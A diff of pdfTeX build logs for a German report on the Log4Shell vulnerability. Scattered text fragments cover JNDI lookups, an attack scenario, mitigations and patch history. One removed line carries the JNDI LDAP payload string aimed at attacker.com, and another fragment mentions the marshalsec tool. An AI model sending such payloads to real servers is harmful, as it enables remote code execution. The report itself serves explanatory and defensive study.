@@ -1,4 +1,4 @@
-This is pdfTeX, Version 3.141592653-2.6-1.40.27 (TeX Live 2025) (preloaded format=pdflatex 2025.11.18)  3 JAN 2026 22:35
+This is pdfTeX, Version 3.141592653-2.6-1.40.27 (TeX Live 2025) (preloaded format=pdflatex 2025.11.18)  6 JAN 2026 14:08
 entering extended mode
  restricted \write18 enabled.
  file:line:error style messages enabled.
@@ -1341,7 +1341,7 @@ Overfull \hbox (7.38489pt too wide) in paragraph at lines 6--7
 \OT1/lmr/m/n/10.95 Die Apache-Log4j-Bibliothek ist ei-nes der am wei-tes-ten ver-brei-te-ten Logging-Frameworks
  []
 
-<figures/Log4j-Timeline-1.png, id=488, 1284.8pt x 722.7pt>
+<figures/Log4j-Timeline-1.png, id=345, 1284.8pt x 722.7pt>
 File: figures/Log4j-Timeline-1.png Graphic file (type png)
 <use figures/Log4j-Timeline-1.png>
 Package pdftex.def Info: figures/Log4j-Timeline-1.png  used on input line 18.
@@ -1360,7 +1360,7 @@ Overfull \hbox (21.67834pt too wide) in paragraph at lines 5--7
 \OT1/lmr/m/n/10.95 Es wird in Un-ter-neh-mens-soft-wa-re, We-ban-wen-dun-gen, Cloud-Diensten, Embedded-Systemen
  []
 
-<figures/Apache_Log4j_Logo.png, id=498, 479.391pt x 198.2607pt>
+<figures/Apache_Log4j_Logo.png, id=355, 479.391pt x 198.2607pt>
 File: figures/Apache_Log4j_Logo.png Graphic file (type png)
 <use figures/Apache_Log4j_Logo.png>
 Package pdftex.def Info: figures/Apache_Log4j_Logo.png  used on input line 10.
@@ -1377,50 +1377,26 @@ Overfull \hbox (9.72707pt too wide) in paragraph at lines 18--19
 
 
 
-[3{/usr/local/texlive/2025/texmf-dist/fonts/enc/dvips/lm/lm-rmtt.enc}]
-Overfull \hbox (28.0664pt too wide) in paragraph at lines 31--32
+[3{/usr/local/texlive/2025/texmf-dist/fonts/enc/dvips/lm/lm-rmtt.enc}])
+Overfull \hbox (28.0664pt too wide) in paragraph at lines 31--68
 []\OT1/lmr/m/n/10.95 Im Kon-text von Java-Anwendungen wird LD-AP []ublicherweise []uber den LDAP-Dienstanbieter
  []
 
-
-Package hyperref Warning: The anchor of a bookmark and its parent's must not
-(hyperref)                be the same. Added a new anchor on input line 33.
-
-LaTeX Font Info:    Trying to load font information for TS1+lmtt on input line 38.
-(/usr/local/texlive/2025/texmf-dist/tex/latex/lm/ts1lmtt.fd
-File: ts1lmtt.fd 2015/05/01 v1.6.1 Font defs for Latin Modern
-)
-LaTeX Font Info:    Trying to load font information for OMS+lmtt on input line 38.
-LaTeX Font Info:    No file OMSlmtt.fd. on input line 38.
-
-
-LaTeX Font Warning: Font shape `OMS/lmtt/m/n' undefined
-(Font)              using `OMS/cmsy/m/n' instead
-(Font)              for symbol `textbraceleft' on input line 38.
-
-
-Overfull \hbox (0.14488pt too wide) in paragraph at lines 38--39
-\TS1/lmtt/m/n/10.95 $\OMS/lmtt/m/n/10.95 f\OT1/lmtt/m/n/10.95 jndi:ldap://attacker.com:389/Exploit\OMS/lmtt/m/n/10.95 g\OT1/lmr/m/n/10.95 ) in einen ge-logg-ten Pa-ra-me-ter wie
- []
-
-
-Overfull \hbox (9.08955pt too wide) in paragraph at lines 42--43
-\OT1/lmr/m/n/10.95 ei-ner Java-Objekt-Referenz, die auf ei-ne ex-ter-ne Res-sour-ce ver-weist (\OT1/lmtt/m/n/10.95 javaCodeBase\OT1/lmr/m/n/10.95 ,
- []
-
-) (./sections/cve_2021_44228/hauptdatei.tex (./sections/cve_2021_44228/beschreibung.tex
-
-[4{/usr/local/texlive/2025/texmf-dist/fonts/enc/dvips/lm/lm-ts1.enc}]
-<figures/Log4Shell_logo.png, id=545, 289.08pt x 129.6042pt>
+(./sections/cve_2021_44228/hauptdatei.tex (./sections/cve_2021_44228/beschreibung.tex
+<figures/Log4Shell_logo.png, id=385, 289.08pt x 129.6042pt>
 File: figures/Log4Shell_logo.png Graphic file (type png)
 <use figures/Log4Shell_logo.png>
 Package pdftex.def Info: figures/Log4Shell_logo.png  used on input line 7.
 (pdftex.def)             Requested size: 144.20251pt x 64.64966pt.
-<figures/log4shell_attack_flow.pdf, id=548, 724.95844pt x 270.25969pt>
+<figures/log4shell_attack_flow.pdf, id=388, 724.95844pt x 270.25969pt>
 File: figures/log4shell_attack_flow.pdf Graphic file (type pdf)
 <use figures/log4shell_attack_flow.pdf>
 Package pdftex.def Info: figures/log4shell_attack_flow.pdf  used on input line 18.
 (pdftex.def)             Requested size: 391.39874pt x 145.9133pt.
+
+
+LaTeX Warning: `h' float specifier changed to `ht'.
+
 ) (./sections/cve_2021_44228/ursache_funktionsweise.tex
 
 Package hyperref Warning: The anchor of a bookmark and its parent's must not
@@ -1428,7 +1404,7 @@ Package hyperref Warning: The anchor of a bookmark and its parent's must not
 
 
 
-[5 <./figures/Log4Shell_logo.png> <./figures/log4shell_attack_flow.pdf>] (/usr/local/texlive/2025/texmf-dist/tex/latex/listings/lstlang1.sty
+[4 <./figures/Log4Shell_logo.png>] (/usr/local/texlive/2025/texmf-dist/tex/latex/listings/lstlang1.sty
 File: lstlang1.sty 2024/09/23 1.10c listings language file
 )
 Package hyperref Info: bookmark level for unknown lstlisting defaults to 0 on input line 13.
@@ -1440,29 +1416,41 @@ LaTeX Font Info:    External font `lmex10' loaded for size
 (Font)              <5> on input line 14.
 
 
-LaTeX Warning: Citation 'baeldung-jndi-overview' on page 6 undefined on input line 30.
+LaTeX Warning: Citation 'baeldung-jndi-overview' on page 5 undefined on input line 30.
 
 
 
-[6]
+[5 <./figures/log4shell_attack_flow.pdf>]
 
-LaTeX Warning: Citation 'baeldung-jndi-overview' on page 7 undefined on input line 34.
+LaTeX Warning: Citation 'baeldung-jndi-overview' on page 6 undefined on input line 34.
 
-<figures/JNDI-architecture.png, id=641, 682.55pt x 356.33125pt>
+LaTeX Font Info:    Trying to load font information for TS1+lmtt on input line 36.
+(/usr/local/texlive/2025/texmf-dist/tex/latex/lm/ts1lmtt.fd
+File: ts1lmtt.fd 2015/05/01 v1.6.1 Font defs for Latin Modern
+)
+LaTeX Font Info:    Trying to load font information for OMS+lmtt on input line 36.
+LaTeX Font Info:    No file OMSlmtt.fd. on input line 36.
+
+
+LaTeX Font Warning: Font shape `OMS/lmtt/m/n' undefined
+(Font)              using `OMS/cmsy/m/n' instead
+(Font)              for symbol `textbraceleft' on input line 36.
+
+<figures/JNDI-architecture.png, id=466, 682.55pt x 356.33125pt>
 File: figures/JNDI-architecture.png Graphic file (type png)
 <use figures/JNDI-architecture.png>
 Package pdftex.def Info: figures/JNDI-architecture.png  used on input line 40.
 (pdftex.def)             Requested size: 309.0pt x 161.31538pt.
-) (./sections/cve_2021_44228/angriffsszenario.tex
 
-[7 <./figures/JNDI-architecture.png>]
+
+[6{/usr/local/texlive/2025/texmf-dist/fonts/enc/dvips/lm/lm-ts1.enc} <./figures/JNDI-architecture.png>]) (./sections/cve_2021_44228/angriffsszenario.tex
 
 Package hyperref Warning: The anchor of a bookmark and its parent's must not
 (hyperref)                be the same. Added a new anchor on input line 6.
 
 
 
-[8{/usr/local/texlive/2025/texmf-dist/fonts/enc/dvips/lm/lm-mathsy.enc}]
+[7]
 Overfull \hbox (2.4129pt too wide) in paragraph at lines 41--42
 \OT1/lmr/m/it/10 Die nach-fol-gend be-schrie-be-nen An-griffs-tech-ni-ken wur-den in ei-ner iso-lier-ten Te-stum-ge-bung durch-
  []
@@ -1481,9 +1469,7 @@ Overfull \hbox (17.13531pt too wide) in paragraph at lines 83--84
 \OT1/lmtt/m/n/10.95 spring-boot-starter-logging \OT1/lmr/m/n/10.95 aus-ge-schlos-sen und durch \OT1/lmtt/m/n/10.95 spring-boot-starter-log4j2
  []
 
-
-
-[9{/usr/local/texlive/2025/texmf-dist/fonts/enc/dvips/lm/lm-mathit.enc}] (/usr/local/texlive/2025/texmf-dist/tex/latex/listings/lstlang1.sty
+(/usr/local/texlive/2025/texmf-dist/tex/latex/listings/lstlang1.sty
 File: lstlang1.sty 2024/09/23 1.10c listings language file
 ) (/usr/local/texlive/2025/texmf-dist/tex/latex/listings/lstmisc.sty
 File: lstmisc.sty 2024/09/23 1.10c (Carsten Heinz)
@@ -1494,7 +1480,7 @@ Overfull \hbox (2.45724pt too wide) in paragraph at lines 118--119
 
 
 
-[10] (/usr/local/texlive/2025/texmf-dist/tex/latex/listings/lstlang1.sty
+[8{/usr/local/texlive/2025/texmf-dist/fonts/enc/dvips/lm/lm-mathsy.enc}] (/usr/local/texlive/2025/texmf-dist/tex/latex/listings/lstlang1.sty
 File: lstlang1.sty 2024/09/23 1.10c listings language file
 ) (/usr/local/texlive/2025/texmf-dist/tex/latex/listings/lstlang1.sty
 File: lstlang1.sty 2024/09/23 1.10c listings language file
@@ -1510,322 +1496,81 @@ Overfull \hbox (11.703pt too wide) in paragraph at lines 167--168
 \OT1/lmr/m/n/10.95 ein-ge-setzt. \OT1/lmtt/m/n/10.95 marshalsec \OT1/lmr/m/n/10.95 ist ein Tool, das f[]ur die Si-cher-heits-for-schung und die Durchf[]uhrung
  []
 
-) (./sections/cve_2021_44228/auswirkungen.tex
+
+
+[9{/usr/local/texlive/2025/texmf-dist/fonts/enc/dvips/lm/lm-mathit.enc}]) (./sections/cve_2021_44228/auswirkungen.tex
+
+[10]
+
+Package hyperref Warning: The anchor of a bookmark and its parent's must not
+(hyperref)                be the same. Added a new anchor on input line 5.
+
+
+Overfull \hbox (11.09549pt too wide) in paragraph at lines 7--8
+\OT1/lmr/m/n/10.95 Be-son-ders kri-tisch war die tran-si-ti-ve Ein-bin-dung []uber Dependency-Management-Systeme,
+ []
+
+
+Overfull \hbox (1.3308pt too wide) in paragraph at lines 11--12
+\OT1/lmr/m/n/10.95 Bereits in den ers-ten 72 Stun-den nach Ver[]offentlichung wur-den []uber 1 Mil-lio-nen Exploit-
+ []
+
+LaTeX Font Info:    Trying to load font information for TS1+lmr on input line 14.
+(/usr/local/texlive/2025/texmf-dist/tex/latex/lm/ts1lmr.fd
+File: ts1lmr.fd 2015/05/01 v1.6.1 Font defs for Latin Modern
+)
+Overfull \hbox (25.67142pt too wide) in paragraph at lines 15--16
+[]\OT1/lmr/bx/n/10.95 Botnet-Integration: \OT1/lmr/m/n/10.95 Ein-bin-dung kom-pro-mit-tier-ter Sys-te-me in DDoS-Infrastrukturen
+ []
+
+) (./sections/cve_2021_44228/gegenmassnahmen.tex
 
 [11]
 
 Package hyperref Warning: The anchor of a bookmark and its parent's must not
 (hyperref)                be the same. Added a new anchor on input line 5.
 
-LaTeX Font Info:    Trying to load font information for TS1+lmr on input line 10.
-(/usr/local/texlive/2025/texmf-dist/tex/latex/lm/ts1lmr.fd
-File: ts1lmr.fd 2015/05/01 v1.6.1 Font defs for Latin Modern
-)
-Overfull \hbox (74.76167pt too wide) in paragraph at lines 16--17
-[]\OT1/lmr/bx/n/10.95 Entwicklungs- und CI/CD-Pipelines: \OT1/lmr/m/n/10.95 Build-Systeme, Container-Orchestrierungsplattformen
+
+Overfull \hbox (46.5522pt too wide) in paragraph at lines 12--13
+[]\OT1/lmr/bx/n/10.95 Versionen 2.10--2.14.1: \OT1/lmr/m/n/10.95 Set-zen der JVM-Property \OT1/lmtt/m/n/10.95 -Dlog4j2.formatMsgNoLookups=true
  []
 
 
-Package hyperref Warning: The anchor of a bookmark and its parent's must not
-(hyperref)                be the same. Added a new anchor on input line 29.
-
-
-
-[12]
-Overfull \hbox (26.87364pt too wide) in paragraph at lines 54--55
-[]\OT1/lmr/bx/n/10.95 Patch-Management-Kosten: \OT1/lmr/m/n/10.95 Un-ter-neh-men muss-ten um-fang-rei-che Notfall-Patching-
+Overfull \hbox (27.63597pt too wide) in paragraph at lines 13--14
+[]\OT1/lmr/bx/n/10.95 Versionen 2.0--2.10: \OT1/lmr/m/n/10.95 Ent-fer-nen der Klas-se \OT1/lmtt/m/n/10.95 JndiLookup.class \OT1/lmr/m/n/10.95 aus \OT1/lmtt/m/n/10.95 log4j-core-*.jar
  []
 
 
-Overfull \hbox (19.6113pt too wide) in paragraph at lines 60--61
-\OT1/lmr/m/n/10.95 Versicherungsanspr[]uchen und hat-te nach-hal-ti-ge Aus-wir-kun-gen auf Pr[]amiengestaltung
+Overfull \hbox (110.61783pt too wide) in paragraph at lines 13--14
+\OT1/lmr/m/n/10.95 mit-tels \OT1/lmtt/m/n/10.95 zip -q -d log4j-core-*.jar org/apache/logging/log4j/core/lookup/JndiLookup.class
  []
 
-) (./sections/cve_2021_44228/gegenmassnahmen.tex
 
-[13]
+Overfull \hbox (10.09172pt too wide) in paragraph at lines 35--36
+[]\OT1/lmr/m/n/10.95 Erkennung verd[]achtiger Child-Prozesse von Java-Anwendungen (\OT1/lmtt/m/n/10.95 curl\OT1/lmr/m/n/10.95 , \OT1/lmtt/m/n/10.95 wget\OT1/lmr/m/n/10.95 , Shells) 
+ []
+
+
+
+[12]) (./sections/cve_2021_44228/patch_historie.tex
 
 Package hyperref Warning: The anchor of a bookmark and its parent's must not
 (hyperref)                be the same. Added a new anchor on input line 5.
 
 
-Overfull \hbox (64.62216pt too wide) in paragraph at lines 14--15
-[]\OT1/lmr/bx/n/10.95 JVM-System-Property: \OT1/lmr/m/n/10.95 Set-zen der Java-Eigenschaft \OT1/lmtt/m/n/10.95 -Dlog4j2.formatMsgNoLookups=true
+Overfull \hbox (16.5726pt too wide) in paragraph at lines 25--26
+[]\OT1/lmr/m/n/10.95 Modifikation der \OT1/lmtt/m/n/10.95 MessagePatternConverter\OT1/lmr/m/n/10.95 -Klasse zur Un-ter-dr[]uckung von Lookup-
  []
 
+))
 
-Overfull \hbox (118.17096pt too wide) in paragraph at lines 16--17
-[]\OT1/lmr/bx/n/10.95 Environment-Variable: \OT1/lmr/m/n/10.95 Al-ter-na-tiv konn-te die Um-ge-bungs-va-ria-ble \OT1/lmtt/m/n/10.95 LOG4J[]FORMAT[]MSG[]NO[]LOOKUPS=true
- []
+[13]
 
-
-Overfull \hbox (21.74239pt too wide) in paragraph at lines 23--24
-\OT1/lmr/m/n/10.95 Diese Me-tho-de war je-doch nur als Not-falll[]osung ge-dacht und er-setz-te kein vollst[]andiges
- []
+LaTeX Warning: Citation 'durumeric:2013:inproceedings' on page 14 undefined on input line 102.
 
 
 
 [14]
-Overfull \hbox (5.40672pt too wide) in paragraph at lines 38--39
-[]\OT1/lmr/m/n/10.95 Allerdings er-wie-sen sich WAF-Regeln auf-grund der zahl-rei-chen Um-ge-hungsm[]oglichkeiten
- []
-
-
-Package hyperref Warning: The anchor of a bookmark and its parent's must not
-(hyperref)                be the same. Added a new anchor on input line 42.
-
-
-Overfull \hbox (3.49097pt too wide) in paragraph at lines 44--45
-\OT1/lmr/m/n/10.95 Log4j-Version. Die Apa-che Soft-wa-re Foun-da-ti-on ver[]offentlichte meh-re-re Patch-Versionen
- []
-
-
-Overfull \hbox (7.64507pt too wide) in paragraph at lines 49--50
-[]\OT1/lmr/bx/n/10.95 Log4j 2.16.0: \OT1/lmr/m/n/10.95 Ent-fern-te die Message-Lookup-Funktionalit[]at vollst[]andig und adres-
- []
-
-
-Overfull \hbox (4.21992pt too wide) in paragraph at lines 65--66
-\OT1/lmr/m/n/10.95 sightVM er-hiel-ten Up-da-tes, um Log4Shell-Schwachstellen []uber Netzwerk-Scanning
- []
-
-
-Package hyperref Warning: The anchor of a bookmark and its parent's must not
-(hyperref)                be the same. Added a new anchor on input line 72.
-
-
-
-[15]
-Overfull \hbox (18.73036pt too wide) in paragraph at lines 83--84
-[]\OT1/lmr/m/n/10.95 Diese Ma^^Y-nah-men ver-hin-der-ten, dass kom-pro-mit-tier-te Sys-te-me mit Angreifer-kontrollierten
- []
-
-
-Package hyperref Warning: The anchor of a bookmark and its parent's must not
-(hyperref)                be the same. Added a new anchor on input line 98.
-
-
-Overfull \hbox (7.35344pt too wide) in paragraph at lines 104--105
-[]\OT1/lmr/m/n/10.95 Anomalie-Erkennung f[]ur aus-ge-hen-de Ver-bin-dun-gen zu un-be-kann-ten LDAP-Servern 
- []
-
-
-Package hyperref Warning: The anchor of a bookmark and its parent's must not
-(hyperref)                be the same. Added a new anchor on input line 122.
-
-
-
-[16]
-Overfull \hbox (16.17874pt too wide) in paragraph at lines 130--131
-[]\OT1/lmr/bx/n/10.95 Continuous Se-cu-ri-ty Tes-ting: \OT1/lmr/m/n/10.95 Au-to-ma-ti-sier-te Si-cher-heits-tests in CI/CD-Pipelines 
- []
-
-
-Overfull \hbox (19.59616pt too wide) in paragraph at lines 157--158
-\OT1/lmr/m/n/10.95 Internationale Si-cher-heits-or-ga-ni-sa-tio-nen ver[]offentlichten um-fas-sen-de Guidance-Dokumente: 
- []
-
-
-Overfull \hbox (11.86751pt too wide) in paragraph at lines 166--167
-[]\OT1/lmr/bx/n/10.95 ENISA (EU): \OT1/lmr/m/n/10.95 Ko-or-di-nier-te eu-rop[]aische Response-Bem[]uhungen und ver[]offentlichte
- []
-
-
-
-[17]) (./sections/cve_2021_44228/patch_historie.tex
-
-Package hyperref Warning: The anchor of a bookmark and its parent's must not
-(hyperref)                be the same. Added a new anchor on input line 5.
-
-
-Overfull \hbox (8.20226pt too wide) in paragraph at lines 13--14
-[]\OT1/lmr/m/n/10.95 Einf[]uhrung der System-Property \OT1/lmtt/m/n/10.95 log4j2.formatMsgNoLookups \OT1/lmr/m/n/10.95 zur ex-pli-zi-ten Kon-
- []
-
-
-Overfull \hbox (31.44409pt too wide) in paragraph at lines 15--16
-[]\OT1/lmr/m/n/10.95 Entfernung der Un-terst[]utzung f[]ur re-mo-te JNDI-Ressourcen in der Default-Konfiguration 
- []
-
-
-Overfull \hbox (25.38835pt too wide) in paragraph at lines 27--28
-[]\OT1/lmr/m/n/10.95 Neue System-Property \OT1/lmtt/m/n/10.95 log4j2.enableJndi \OT1/lmr/m/n/10.95 zur ex-pli-zi-ten Ak-ti-vie-rung (stan-dardm[]a^^Yig
- []
-
-
-
-[18]
-Underfull \hbox (badness 10000) in paragraph at lines 72--72
-[]|\OT1/lmr/bx/n/10 Betroffene Ver-sio-
- []
-
-
-Underfull \hbox (badness 10000) in paragraph at lines 74--74
-[]|\OT1/lmr/m/n/10 Unsichere JNDI-Lookups in
- []
-
-
-Underfull \hbox (badness 10000) in paragraph at lines 74--74
-\OT1/lmr/m/n/10 Message-Patterns mit au-to-ma-
- []
-
-
-Underfull \hbox (badness 5771) in paragraph at lines 74--75
-[]|\OT1/lmr/m/n/10 Unvollst[]andiger Fix: JN-DI wei-
- []
-
-
-Underfull \hbox (badness 1762) in paragraph at lines 74--75
-\OT1/lmr/m/n/10 ter-hin []uber Pattern-Layouts und
- []
-
-LaTeX Font Info:    Trying to load font information for OMS+lmr on input line 76.
-(/usr/local/texlive/2025/texmf-dist/tex/latex/lm/omslmr.fd
-File: omslmr.fd 2015/05/01 v1.6.1 Font defs for Latin Modern
-)
-LaTeX Font Info:    Font shape `OMS/lmr/m/n' in size <10> not available
-(Font)              Font shape `OMS/lmsy/m/n' tried instead on input line 76.
-
-Underfull \hbox (badness 10000) in paragraph at lines 76--77
-[]|\OT1/lmr/m/n/10 Spezifische Log-Pattern-Layouts
- []
-
-
-Underfull \hbox (badness 10000) in paragraph at lines 78--79
-[]|\OT1/lmr/m/n/10 RCE in nicht-default Kon-fi-
- []
-
-
-Underfull \hbox (badness 10000) in paragraph at lines 78--79
-\OT1/lmr/m/n/10 gu-ra-tio-nen; DoS in Default-
- []
-
-
-Underfull \hbox (badness 10000) in paragraph at lines 80--80
-[]|\OT1/lmr/m/n/10 Sehr ein-fach: Di-rek-te Payload-
- []
-
-
-Underfull \hbox (badness 10000) in paragraph at lines 80--81
-[]|\OT1/lmr/m/n/10 Komplex: Er-for-dert spe-zi-el-le
- []
-
-
-Underfull \hbox (badness 10000) in paragraph at lines 82--82
-[]|\OT1/lmr/m/n/10 Keine be-son-de-ren Vor-aus-set-zun-
- []
-
-
-Underfull \hbox (badness 10000) in paragraph at lines 82--82
-\OT1/lmr/m/n/10 gen; funk-tio-niert mit Default-
- []
-
-
-Underfull \hbox (badness 10000) in paragraph at lines 82--83
-[]|\OT1/lmr/m/n/10 Anf[]allige Pattern-Layouts (z.B.
- []
-
-
-Underfull \hbox (badness 10000) in paragraph at lines 84--84
-[]|\OT1/lmr/bx/n/10 Exploit-
- []
-
-
-Underfull \hbox (badness 10000) in paragraph at lines 84--84
-[]|\OT1/lmr/m/n/10 Niedrig: []Offentlich verf[]ugbare
- []
-
-
-Underfull \hbox (badness 10000) in paragraph at lines 86--86
-[]|\OT1/lmr/bx/n/10 Beobachtete Ex-
- []
-
-
-Underfull \hbox (badness 10000) in paragraph at lines 86--87
-[]|\OT1/lmr/m/n/10 Begrenzte ge-ziel-te An-grif-fe;
- []
-
-
-Underfull \hbox (badness 10000) in paragraph at lines 86--87
-\OT1/lmr/m/n/10 haupts[]achlich in spe-zi-fi-schen
- []
-
-
-Underfull \hbox (badness 10000) in paragraph at lines 90--90
-[]|\OT1/lmr/m/n/10 Deaktivierung Message-Lookups,
- []
-
-
-Underfull \hbox (badness 1584) in paragraph at lines 90--91
-[]|\OT1/lmr/m/n/10 Vollst[]andige Ent-fer-nung Message-
- []
-
-
-Underfull \hbox (badness 2753) in paragraph at lines 90--91
-\OT1/lmr/m/n/10 Lookup-Funktionalit[]at; JN-DI per
- []
-
-
-Overfull \hbox (14.28712pt too wide) in paragraph at lines 92--92
-[]|\OT1/lmtt/m/n/10 -Dlog4j2.formatMsgNoLookups=true\OT1/lmr/m/n/10 ;
- []
-
-
-Underfull \hbox (badness 4096) in paragraph at lines 94--94
-[]|\OT1/lmr/m/n/10 Unsichere Fea-tu-res soll-ten nicht
- []
-
-
-Underfull \hbox (badness 10000) in paragraph at lines 94--95
-[]|\OT1/lmr/m/n/10 Unvollst[]andige Pat-ches k[]onnen
- []
-
-
-Overfull \hbox (24.56493pt too wide) in paragraph at lines 64--97
- [][] 
- []
-
-
-Package hyperref Warning: The anchor of a bookmark and its parent's must not
-(hyperref)                be the same. Added a new anchor on input line 105.
-
-
-
-[19]
-
-[20]
-
-Package hyperref Warning: The anchor of a bookmark and its parent's must not
-(hyperref)                be the same. Added a new anchor on input line 139.
-
-
-Overfull \hbox (52.95197pt too wide) in paragraph at lines 212--213
- [][] 
- []
-
-
-
-[21]
-Overfull \hbox (0.47989pt too wide) in paragraph at lines 228--229
-\OT1/lmr/m/n/10.95 Pat-ches ver-deut-lich-te die Her-aus-for-de-run-gen bei der vollst[]andigen Be-he-bung kom-
- []
-
-
-
-[22]))
-Overfull \hbox (31.20135pt too wide) in paragraph at lines 261--70
-\OT1/lmr/m/n/10.95 schnel-ler Response-F[]ahigkeiten und der kon-ti-nu-ier-li-chen War-tung von Soft-wa-reabh[]angigkeiten
- []
-
-
-
-[23]
-
-LaTeX Warning: Citation 'durumeric:2013:inproceedings' on page 24 undefined on input line 102.
-
-
-
-[24{/usr/local/texlive/2025/texmf-dist/fonts/enc/dvips/lm/lm-rmsc.enc}]
 Overfull \hbox (0.40602pt too wide) in paragraph at lines 108--108
 []\OT1/lmr/m/n/10.95 VMware Se-cu-ri-ty Re-spon-se Cen-ter. \OT1/lmr/m/it/10.95 In-ves-ti-ga-ting CVE-2021-44228 Log4Shell Vul-
  []
@@ -1836,7 +1581,7 @@ Package biblatex Warning: No driver for 'rfc'.
 
 
 Overfull \hbox (5.5127pt too wide) in paragraph at lines 108--108
-\OT1/lmr/m/sc/10.95 url\OT1/lmr/m/n/10.95 : []$https : / / nvd . nist . gov / vuln / detail / CVE -[] 2021 -[] 44228$[] (be-sucht am 18. 12. 2024). 
+\OT1/lmr/m/sc/10.95 url\OT1/lmr/m/n/10.95 : []$https : / / nvd . nist . gov / vuln / detail / CVE -[] 2021 -[] 44228$[] (be-sucht am 31. 12. 2025). 
  []
 
 
@@ -1851,19 +1596,9 @@ Overfull \hbox (17.03947pt too wide) in paragraph at lines 108--108
 
 
 
-[25]
-Overfull \hbox (5.5127pt too wide) in paragraph at lines 108--108
-\OT1/lmr/m/sc/10.95 url\OT1/lmr/m/n/10.95 : []$https : / / nvd . nist . gov / vuln / detail / CVE -[] 2021 -[] 45046$[] (be-sucht am 31. 12. 2025). 
- []
+[15{/usr/local/texlive/2025/texmf-dist/fonts/enc/dvips/lm/lm-rmsc.enc}]
 
-
-Overfull \hbox (5.5127pt too wide) in paragraph at lines 108--108
-\OT1/lmr/m/sc/10.95 url\OT1/lmr/m/n/10.95 : []$https : / / nvd . nist . gov / vuln / detail / CVE -[] 2021 -[] 45105$[] (be-sucht am 31. 12. 2025). 
- []
-
-
-
-[26]
+[16]
 \tf@toc=\write7
 \openout7 = `main.toc'.
 
@@ -1889,24 +1624,24 @@ LaTeX Font Warning: Some font shapes were not available, defaults substituted.
 LaTeX Warning: There were undefined references.
 
 Package rerunfilecheck Info: File `main.out' has not changed.
-(rerunfilecheck)             Checksum: 5AE0E38971120134A77D6333DC90D9B7;15619.
+(rerunfilecheck)             Checksum: 4334404410D79DD3E318CB85882B1C4E;8405.
 Package logreq Info: Writing requests to 'main.run.xml'.
 \openout1 = `main.run.xml'.
 
  ) 
 Here is how much of TeX's memory you used:
- 38842 strings out of 473190
- 754019 string characters out of 5715799
- 1661305 words of memory out of 5000000
- 61173 multiletter control sequences out of 15000+600000
- 623889 words of font info for 99 fonts, out of 8000000 for 9000
+ 38538 strings out of 473190
+ 747699 string characters out of 5715799
+ 1719382 words of memory out of 5000000
+ 60923 multiletter control sequences out of 15000+600000
+ 620273 words of font info for 96 fonts, out of 8000000 for 9000
  1145 hyphenation exceptions out of 8191
  89i,12n,94p,1274b,3121s stack positions out of 10000i,1000n,20000p,200000b,200000s
-</usr/local/texlive/2025/texmf-dist/fonts/type1/public/amsfonts/cm/cmsy10.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/amsfonts/latxfont/lcircle1.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmbx10.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmbx12.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmcsc10.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmmi9.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmr10.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmr12.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmr17.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmr7.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmr9.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmri10.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmsy10.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmsy9.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmtk10.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmtt10.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmtt9.pfb>
-Output written on main.pdf (33 pages, 856250 bytes).
+</usr/local/texlive/2025/texmf-dist/fonts/type1/public/amsfonts/cm/cmsy10.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/amsfonts/latxfont/lcircle1.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmbx10.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmbx12.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmcsc10.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmmi9.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmr10.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmr12.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmr17.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmri10.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmsy10.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmsy9.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmtk10.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmtt10.pfb></usr/local/texlive/2025/texmf-dist/fonts/type1/public/lm/lmtt9.pfb>
+Output written on main.pdf (23 pages, 768778 bytes).
 PDF statistics:
- 1085 PDF objects out of 1200 (max. 8388607)
- 950 compressed objects within 10 object streams
- 255 named destinations out of 1000 (max. 500000)
- 774 words of extra memory for PDF output out of 10000 (max. 10000000)
+ 807 PDF objects out of 1000 (max. 8388607)
+ 688 compressed objects within 7 object streams
+ 204 named destinations out of 1000 (max. 500000)
+ 526 words of extra memory for PDF output out of 10000 (max. 10000000)
 
